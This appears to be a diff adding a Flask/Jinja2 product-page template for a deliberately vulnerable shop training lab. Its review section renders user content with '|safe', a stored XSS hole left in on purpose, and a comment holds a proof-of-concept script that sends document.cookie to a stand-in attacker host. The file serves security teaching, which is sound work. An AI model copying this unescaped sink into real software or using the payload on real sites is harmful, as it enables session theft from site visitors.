@@ -1,0 +1,120 @@
+{% extends "base.html" %}
+{% block title %}{{ p.name }}{% endblock %}
+
+{% block content %}
+<section class="page">
+  <div class="container">
+    <div class="crumbs">
+      <a href="{{ url_for('index') }}">Shop</a> / <a href="{{ url_for('index', category=p.category) }}">{{ p.category }}</a> / {{ p.name }}
+    </div>
+
+    <div class="product-layout">
+      <div class="product-visual">
+        <img src="{{ url_for('static', filename='img/' ~ p.image) }}" alt="{{ p.name }}">
+      </div>
+
+      <div class="product-info">
+        <span class="tag">{{ p.category }}</span>
+        <h1 style="margin-top:.6rem">{{ p.name }}</h1>
+        <div class="row small muted">
+          <span class="stars">★★★★★</span>
+          <span>{{ reviews|length }} review(s)</span>
+          <span>·</span>
+          <span>Serial <span class="mono">{{ p.serial }}</span></span>
+        </div>
+
+        <div class="product-price">${{ '%.2f'|format(p.price) }}</div>
+        <p class="muted">{{ p.description }}</p>
+
+        {% if signature_ok %}
+          <div class="sig">
+            🔐 <strong>Authenticity verified</strong> — SHA-256 signature matches the catalogue record.
+          </div>
+        {% else %}
+          <div class="sig bad">⚠ Signature mismatch — this product record may have been tampered with.</div>
+        {% endif %}
+
+        <ul class="specs">
+          <li>In stock: {{ p.stock }} units · ships in 48 h</li>
+          <li>30-day returns, 2-year warranty</li>
+          <li>Secure checkout with AES-256-GCM card storage</li>
+        </ul>
+
+        <div class="row wrap">
+          <form method="post" action="{{ url_for('cart_add', product_id=p.id) }}" class="row">
+            <div class="qty-form">
+              <input type="number" name="qty" value="1" min="1" max="{{ p.stock }}" aria-label="Quantity">
+            </div>
+            <button class="btn btn-primary" type="submit" {{ 'disabled' if p.stock < 1 }}>Add to cart</button>
+          </form>
+          <a class="btn btn-ghost" href="{{ url_for('cart') }}">View cart</a>
+        </div>
+
+        <p class="help mt-3">
+          Catalogue signature: <span class="mono" style="word-break:break-all">{{ p.signature[:32] }}…</span>
+        </p>
+      </div>
+    </div>
+
+    <!-- ------------------------------------------------------------ reviews -->
+    <section class="reviews">
+      <div class="section-head">
+        <div><h2>Customer reviews</h2><p class="muted">{{ reviews|length }} verified purchase(s)</p></div>
+      </div>
+
+      <div class="two-col">
+        <div>
+          {% for r in reviews %}
+            <article class="review">
+              <div class="review-head">
+                <span class="avatar">{{ r.username[0] }}</span>
+                <strong>{{ r.username }}</strong>
+                <span class="stars">{{ '★' * r.rating }}{{ '☆' * (5 - r.rating) }}</span>
+                <span class="small faint" style="margin-left:auto">{{ r.created_at }}</span>
+              </div>
+              <!-- ==========================================================
+                   [VULN: STORED XSS — SINK]
+                   Review bodies are rendered with |safe. A payload stored by
+                   any logged-in user executes in every visitor's browser.
+                   PoC: <script>fetch('//attacker/?'+document.cookie)</script>
+                   ========================================================== -->
+              <p>{{ r.content|safe }}</p>
+            </article>
+          {% else %}
+            <div class="empty" style="padding:2rem">
+              <p class="mb-0">No reviews yet. Be the first.</p>
+            </div>
+          {% endfor %}
+        </div>
+
+        <div class="form-card">
+          <h3 style="font-size:1.05rem">Leave a review</h3>
+          {% if me %}
+            <form method="post" action="{{ url_for('add_review', product_id=p.id) }}">
+              <div class="field">
+                <label for="rating">Rating</label>
+                <select id="rating" name="rating">
+                  <option value="5">★★★★★ — excellent</option>
+                  <option value="4">★★★★☆ — good</option>
+                  <option value="3">★★★☆☆ — okay</option>
+                  <option value="2">★★☆☆☆ — poor</option>
+                  <option value="1">★☆☆☆☆ — bad</option>
+                </select>
+              </div>
+              <div class="field">
+                <label for="content">Your review</label>
+                <textarea id="content" name="content" placeholder="What did you think?" required></textarea>
+                <div class="help">HTML is accepted — this is the lab's XSS sink.</div>
+              </div>
+              <button class="btn btn-dark btn-block" type="submit">Post review</button>
+            </form>
+          {% else %}
+            <p class="muted small">You need an account to review this product.</p>
+            <a class="btn btn-primary" href="{{ url_for('login', next=request.path) }}">Sign in to review</a>
+          {% endif %}
+        </div>
+      </div>
+    </section>
+  </div>
+</section>
+{% endblock %}
